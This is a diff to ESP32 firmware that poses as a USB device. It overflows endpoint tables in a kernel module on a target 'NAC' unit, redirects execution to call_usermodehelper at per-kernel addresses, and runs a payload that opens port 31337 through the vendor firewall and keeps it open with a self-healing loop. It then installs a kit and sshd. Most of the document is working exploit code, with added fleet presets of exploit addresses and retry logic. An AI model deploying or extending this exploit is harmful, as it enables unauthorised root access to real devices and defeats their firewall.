@@ -65,15 +65,47 @@
 #define NAC_AP_PASS        "openmynac"
 #define NAC_INSTALL_TRIES      3     /* full shell sessions per install (light retry) */
 #define NAC_SEND_STALL_MS    20000   /* send progress stall budget before retrying  */
-#define NAC_HELPER_DEF     0x8003e7c0u   /* call_usermodehelper address, 3.10.53-rt56 ko
-                                          * (combo 1, built-in). The 3.10.17-rt12 ko
-                                          * address is the NVS "helper" value */
-#define NAC_EPS_DEF        18            /* combo 0 (kernel 3.10.17-rt12): int-IN chunks;
-                                          * that ko routes them to the INT-IN table
-                                          * at sp+136, saved LR = slot 17 */
-#define NAC_EPS4_DEF       26            /* combo 1 (kernel 3.10.53-rt56): bulk-IN
-                                          * chunks; that ko routes them to the
-                                          * bulk-IN table at sp+104, LR = slot 25 */
+/* ---- fleet preset: compile-time defaults of a fresh card (NVS empty) ----
+ * NVS always wins once set, and reflash does not clear it: the preset only
+ * chooses what ships in each bin. CMake injects NAC_PRESET from the
+ * environment; tools/build_presets.cmd builds all three:
+ *   0 -> open-my-nac-aio2.bin   fw 1.6.0-aio2  AIO Wave 2 helper
+ *   1 -> open-my-nac-wave1.bin  fw 1.6.0-w1    Wave 1 (ps-111011)
+ *   2 -> open-my-nac.bin        fw 1.6.0       default (Wave 2 + Wave 3/4)
+ * Every preset serves combo 0 (3.10.17-rt12, int-IN) first: Wave 2 units
+ * fire on the first enumeration; the 3.10.53-rt56 units are inert there and
+ * the install cycle retries combo 1 (bulk-IN) seconds later on the same
+ * contact, so one card covers both families. Presets differ by the
+ * per-build constants only:
+ *   aio2:  helper4 = 0x4003e7a0 (AIO wave 2 kernel, base 0x40008000)
+ *   wave1: eps 19 + helper17 = 0x40041114 (ps-111011, LR = int-IN slot 18)
+ * Combo geometry: wave2 ko LR = int-IN slot 17 (eps 18); rt56 ko LR =
+ * bulk-IN slot 25 (eps 26). Helpers are per kernel build. */
+#ifndef NAC_PRESET
+#define NAC_PRESET 2
+#endif
+#if NAC_PRESET == 0
+#define NAC_COMBO_DEF      0
+#define NAC_HELPER_DEF     0x4003e7a0u   /* combo 1: AIO wave 2 kernel (3.10.53-rt56) */
+#define NAC_HELPER_DEF17   0x40037f64u   /* combo 0: wave2 kernel (3.10.17-rt12) */
+#define NAC_EPS_DEF        18
+#define NAC_EPS4_DEF       26
+#define NAC_FW_VERSION     "1.6.0-aio2"
+#elif NAC_PRESET == 1
+#define NAC_COMBO_DEF      0
+#define NAC_HELPER_DEF17   0x40041114u   /* combo 0: wave1 kernel (3.10.17-ps-111011-rt12) */
+#define NAC_HELPER_DEF     0x8003e7c0u   /* combo 1: std wave 3/4 kernel */
+#define NAC_EPS_DEF        19            /* wave1 ko: LR = int-IN slot 18 */
+#define NAC_EPS4_DEF       26
+#define NAC_FW_VERSION     "1.6.0-w1"
+#else
+#define NAC_COMBO_DEF      0
+#define NAC_HELPER_DEF     0x8003e7c0u   /* combo 1: std wave 3/4 kernel (3.10.53-rt56) */
+#define NAC_HELPER_DEF17   0x40037f64u   /* combo 0: wave2 kernel (3.10.17-rt12) */
+#define NAC_EPS_DEF        18
+#define NAC_EPS4_DEF       26
+#define NAC_FW_VERSION     "1.6.0"
+#endif
 /* Built-in payload, single for all families: opens :31337 through the vendor
  * firewall and keeps it open with a self-healing loop that re-inserts the
  * ACCEPT rules at HEAD of INPUT/OUTPUT every 30 s (inserted rules are evaluated
@@ -86,7 +118,6 @@
 #define NAC_WIFI_TX_025DBM 68            /* 17 dBm: bus-powered peaks */
 #define NAC_LOG_LINES      200
 #define NAC_LOG_TEXT       128
-#define NAC_FW_VERSION     "1.5.16"
 
 /* ================= reset-reason persistence =================
  * RTC slow memory survives soft resets: boot counter + reset reason are
@@ -138,12 +169,15 @@ void dcd_disconnect(uint8_t rhport);
 
 static uint8_t    g_blob[NAC_BLOB_MAX];
 static nac_blob_t g_view;
-static uint32_t   g_helper = NAC_HELPER_DEF;   /* combo-0 helper (NVS)   */
+static uint32_t   g_helper = NAC_HELPER_DEF17; /* combo-0 helper (NVS)   */
+static uint32_t   g_helper4 = NAC_HELPER_DEF;  /* combo-1 helper (NVS)   */
 static unsigned   g_nac_eps4 = NAC_EPS4_DEF;   /* combo-1 endpoint count    */
-/* mono-firmware: active/learned blob combo. 0 = kernel 3.10.17-rt12 ko (int-IN),
- * 1 = kernel 3.10.53-rt56 ko (bulk-IN). install_task cycles both until the
- * listener answers; the winner is persisted in NVS "combo". */
-static int        g_combo = 0;
+/* mono-firmware: served blob combo. 0 = kernel 3.10.17-rt12 ko (int-IN),
+ * 1 = kernel 3.10.53-rt56 ko (bulk-IN). install_task cycles 3_10_17 first
+ * then 3_10_53 (fixed order: combo 0 is the safe first probe on both
+ * families); NVS "combo" holds the served blob - set by the 'family'
+ * command or the fleet preset. */
+static int        g_combo = NAC_COMBO_DEF;
 static unsigned   g_nac_eps = NAC_EPS_DEF;
 
 /* benign config: 9 bytes, zero interfaces (re-enumeration park);
@@ -289,6 +323,7 @@ static void helper_nvs_save(uint32_t helper)
         return;
     }
     e  = nvs_set_u32(h, "helper", helper);
+    e |= nvs_set_u32(h, "helper4", g_helper4);
     e |= nvs_set_u32(h, "epsi", g_nac_eps);   /* combo 0 (3.10.17-rt12) eps */
     e |= nvs_set_u32(h, "eps4", g_nac_eps4);  /* combo 1 (3.10.53-rt56) eps */
     e |= nvs_commit(h);
@@ -304,7 +339,7 @@ static void helper_nvs_save(uint32_t helper)
 static const char *payload_build(void)
 {
     /* one self-healing payload for both combos (see NAC_CMD) */
-    uint32_t helper = g_combo ? NAC_HELPER_DEF : g_helper;
+    uint32_t helper = g_combo ? g_helper4 : g_helper;
     unsigned eps    = g_combo ? g_nac_eps4     : g_nac_eps;
     unsigned type   = g_combo ? 2u /* bulk-IN */ : 3u /* int-IN  */;
     const char *err = nac_build(NAC_CMD, helper, eps, type,
@@ -761,11 +796,12 @@ static void install_task(void *arg)
     if (s >= 0) {
         NLOG("install: :31337 already open - skipping fire, installing now");
     } else {
-        /* mono-firmware cycle: learned combo first, then the other. A
-         * wrong-family overflow is CLEAN (chunks land in a harmless table,
-         * probe just returns -ENODEV) so the host re-enumerates happily on
-         * the next soft replug. */
-        int order[2] = { g_combo, 1 - g_combo };
+        /* Fixed cycle order: 3.10.17 (combo 0) first. int-IN/18 is inert on
+         * the rt56 ko (no fire, no wedge), while combo 1 on an rt12 unit
+         * corrupts saved registers and can wedge its USB - so the served
+         * blob must stay on combo 0 unless the target generation is known
+         * ('family' command). */
+        int order[2] = { 0, 1 };
         for (int k = 0; k < 2 && s < 0; k++) {
             g_combo = order[k];
             const char *err = payload_build();
@@ -783,21 +819,16 @@ static void install_task(void *arg)
                      " the host hub is wedged (stuck khubd) only an NAC reboot"
                      " helps");
             inst_set_step("wait :31337");
-            s = inst_connect_once(ip, 31337, 20);
-            if (s >= 0 && g_combo != order[0]) {
-                NLOG("install: family detected - combo %d saved to NVS",
-                     g_combo);
-                nvs_handle_t hc;
-                if (nvs_open("openmy", NVS_READWRITE, &hc) == ESP_OK) {
-                    nvs_set_u8(hc, "combo", (uint8_t) g_combo);
-                    nvs_commit(hc); nvs_close(hc);
-                }
-            }
+            s = inst_connect_once(ip, 31337, 8);
+            if (s >= 0 && g_combo != order[0])
+                NLOG("install: family detected - combo %d", g_combo);
         }
     }
     if (s < 0) {
         NLOG("install: nothing on %s:31337 after both combos - fired too "
-             "early, outside the host window, or wrong IP", ip);
+             "early, wrong IP, or the card booted on the wrong family", ip);
+        NLOG("install: recovery - set 'family 3_10_17' (rt12) or 'family "
+             "3_10_53' (rt56), then reboot the card: fire cannot re-enumerate");
         g_inst = INST_FAIL; inst_set_step("no shell");
         goto done;
     }
@@ -955,6 +986,12 @@ static void px_reader(void *arg)
         } else {
             NLOG("proxy: live shell on %s:31337 - terminal attached", host);
             inst_set_step("ssh active");
+            /* The listener shell is not a login shell: hand it the system bus
+             * address so 'reboot' (NSM D-Bus RequestNodeRestart) works. Sent
+             * right after the echo probe, so every (re)connection gets it. */
+            static const char px_env[] =
+                "export DBUS_SYSTEM_BUS_ADDRESS=unix:path=/var/run/dbus/system_bus_socket\n";
+            inst_send_all(own, px_env, sizeof px_env - 1);
             char buf[512], part[192];
             size_t plen = 0;
             int    idle = 0;
@@ -1192,12 +1229,12 @@ static void nac_exec(const char *line, char *out, size_t outsz)
     if (!strcmp(kw, "help")) {
         RET("help | status | log clear\n"
             "fire               reset serve budget + re-enumerate\n"
-            "helper [0xADDR]    call_usermodehelper address, 3.10.17-rt12 kernel ko\n"
-            "                   (0x40037f64); the 3.10.53-rt56 helper is built in\n"
+            "helper [0x]ADDR    call_usermodehelper address, hex with or without\n"
+            "                   0x; defaults: rt12 40037f64, rt56 8003e7c0\n"
             "eps [N]            endpoint count override of the active combo\n"
             "                   (defaults: 3.10.17-rt12 int-IN 18, 3.10.53-rt56 bulk-IN 26)\n"
-            "family [3_10_17|3_10_53]  blob family to try first (auto-detected\n"
-            "                   on the first successful install, then persisted)\n"
+            "family [3_10_17|3_10_53]  blob family served first; installs\n"
+            "                   always cycle 3_10_17 then 3_10_53\n"
 
             "install [nac-ip]   kit+sshd via the NAC listener (no ip: detected)\n"
             "proxy [ip] [port=23] | proxy off   (no args: the detected NAC)\n"
@@ -1289,11 +1326,24 @@ static void nac_exec(const char *line, char *out, size_t outsz)
         }
     } else if (!strcmp(kw, "helper")) {
         if (rest[0]) {
-            g_helper = (uint32_t) strtoul(rest, NULL, 0);
+            /* hex address, "0x" prefix optional: skip the prefix if present and
+             * parse the rest as base 16 (strtoul base 0 would read a bare
+             * 40037f64 as decimal 40037 and stop at 'f' - silently wrong) */
+            const char *hd = (!strncmp(rest, "0x", 2) || !strncmp(rest, "0X", 2))
+                           ? rest + 2 : rest;
+            char *end = NULL;
+            unsigned long v = strtoul(hd, &end, 16);
+            if (end == hd || *end || v == 0 || (size_t)(end - hd) > 8)
+                RET("helper: bad address '%s' - hex digits only, 0x optional", rest);
+            uint32_t a = (uint32_t) v;
+            if (g_combo) g_helper4 = a; else g_helper = a;
             const char *err = payload_build();
             if (err) RET("helper: %s", err);
-            else { helper_nvs_save(g_helper); RET("helper: 0x%08x (rebuilt)", (unsigned) g_helper); }
-        } else RET("helper: 0x%08x  eps: %u", (unsigned) g_helper, g_nac_eps);
+            else { helper_nvs_save(g_helper);
+                   RET("helper: 0x%08x set for combo %d (%s) - rebuilt", (unsigned) a,
+                       g_combo, g_combo ? "3.10.53-rt56" : "3.10.17-rt12"); }
+        } else RET("helper: combo0=0x%08x combo1=0x%08x  [active combo %d]",
+                   (unsigned) g_helper, (unsigned) g_helper4, g_combo);
     } else if (!strcmp(kw, "eps")) {
         if (rest[0]) {
             unsigned n = (unsigned) strtoul(rest, NULL, 0);
@@ -1472,7 +1522,7 @@ static esp_err_t h_api_get(httpd_req_t *r)
     xSemaphoreGive(g_log_mx);
     if (!js) { httpd_resp_send_err(r, HTTPD_500_INTERNAL_SERVER_ERROR, NULL); return ESP_OK; }
     size_t n = (size_t) snprintf(js, cap,
-        "{\"vid\":%u,\"pid\":%u,\"helper\":\"0x%08x\","
+        "{\"vid\":%u,\"pid\":%u,\"helper\":\"0x%08x\",\"helper4\":\"0x%08x\","
         "\"armed\":%s,\"cfgcb\":%u,\"mounted\":%s,\"blob\":%u,\"cfg\":%u,"
         "\"proxy\":\"%s\",\"sta\":%s,\"inst\":\"%s\",\"istep\":\"%s\","
         "\"kit\":%u,\"seq\":%u,\"boot\":%u,\"auto\":%s,\"fw\":\"%s\","
@@ -1482,6 +1532,7 @@ static esp_err_t h_api_get(httpd_req_t *r)
         (unsigned)(g_view.dev[8] | g_view.dev[9] << 8),
         (unsigned)(g_view.dev[10] | g_view.dev[11] << 8),
         (unsigned) g_helper,
+        (unsigned) g_helper4,
         s_cfg_cb_calls < NAC_SERVE_CALLS ? "true" : "false",
         (unsigned) s_cfg_cb_calls, s_mounted ? "true" : "false",
         (unsigned) g_view.file_len, (unsigned) g_view.cfg_len,
@@ -1627,10 +1678,14 @@ static esp_err_t h_update(httpd_req_t *r)
     else   NLOG("ota: ok - booting %s in 800 ms", part->label);
 
     s_ota_busy = false;
+    /* One reply in ONE send: httpd_resp_send stamps Content-Length from the
+     * length of the first call only, so splitting the JSON across several
+     * sendstr calls declares a short Content-Length and the browser ends up
+     * parsing a truncated body as a failure. Build the whole reply first. */
+    char resp[80];
+    snprintf(resp, sizeof resp, "{\"ok\":true,\"partition\":\"%s\"}", part->label);
     httpd_resp_set_type(r, "application/json");
-    httpd_resp_sendstr(r, "{\"ok\":true,\"partition\":\"");
-    httpd_resp_sendstr(r, part->label);
-    httpd_resp_sendstr(r, "\"}");
+    httpd_resp_sendstr(r, resp);
     vTaskDelay(pdMS_TO_TICKS(800));
     esp_restart();
     return ESP_OK;                      /* not reached */
@@ -1753,13 +1808,41 @@ void app_main(void)
     s_rtcboot.magic       = RTCB_MAGIC;
     s_boot_n              = ++s_rtcboot.boots;
 
+    /* fw change (OTA or reflash): drop the per-card exploit settings when the
+     * stored version differs (or is absent) so the firmware preset takes over
+     * - a stale helper or a stale combo is the classic misfire. LED/STA/auto
+     * survive, and the version key is written only when it changes (no
+     * per-boot flash wear). A same-version OTA keeps its settings. */
+    {
+        nvs_handle_t hv;
+        if (nvs_open("openmy", NVS_READWRITE, &hv) == ESP_OK) {
+            char ver[16] = "";
+            size_t vlen = sizeof ver;
+            if (nvs_get_str(hv, "fwver", ver, &vlen) != ESP_OK) ver[0] = 0;
+            if (!ver[0] || strcmp(ver, NAC_FW_VERSION) != 0) {
+                if (ver[0])
+                    NLOG("fw %s -> %s: combo/helper/eps reset to preset",
+                         ver, NAC_FW_VERSION);
+                nvs_erase_key(hv, "combo");
+                nvs_erase_key(hv, "helper");
+                nvs_erase_key(hv, "helper4");
+                nvs_erase_key(hv, "epsi");
+                nvs_erase_key(hv, "eps4");
+                nvs_set_str(hv, "fwver", NAC_FW_VERSION);
+                nvs_commit(hv);
+            }
+            nvs_close(hv);
+        }
+    }
+
     /* NVS: helper address + auto flag */
     nvs_handle_t nh;
     if (nvs_open("openmy", NVS_READONLY, &nh) == ESP_OK) {
-        uint32_t hp = 0;
+        uint32_t hp = 0, h4 = 0;
         uint8_t au = 1;
         uint32_t ep = 0, e4 = 0;
         if (nvs_get_u32(nh, "helper", &hp) == ESP_OK && hp) g_helper = hp;
+        if (nvs_get_u32(nh, "helper4", &h4) == ESP_OK && h4) g_helper4 = h4;
         if (nvs_get_u32(nh, "epsi", &ep) == ESP_OK && ep >= 10 && ep <= 64)
             g_nac_eps = ep;
         if (nvs_get_u32(nh, "eps4", &e4) == ESP_OK && e4 >= 10 && e4 <= 64)
@@ -1814,8 +1897,8 @@ void app_main(void)
          (unsigned) s_boot_n, reset_reason_str(s_reason_now),
          reset_reason_str(s_reason_prev));
     NLOG("fw v%s  slot %s", NAC_FW_VERSION, boot_slot());
-    NLOG("helper: 0x%08x  serves: %d  payload: built-in ssh listener",
-         (unsigned) g_helper, NAC_SERVE_CALLS);
+    NLOG("helper: c0=0x%08x c1=0x%08x  serves: %d  payload: built-in ssh listener",
+         (unsigned) g_helper, (unsigned) g_helper4, NAC_SERVE_CALLS);
     NLOG("plug the OTG port into the target");
     NLOG("==================================================");
 }
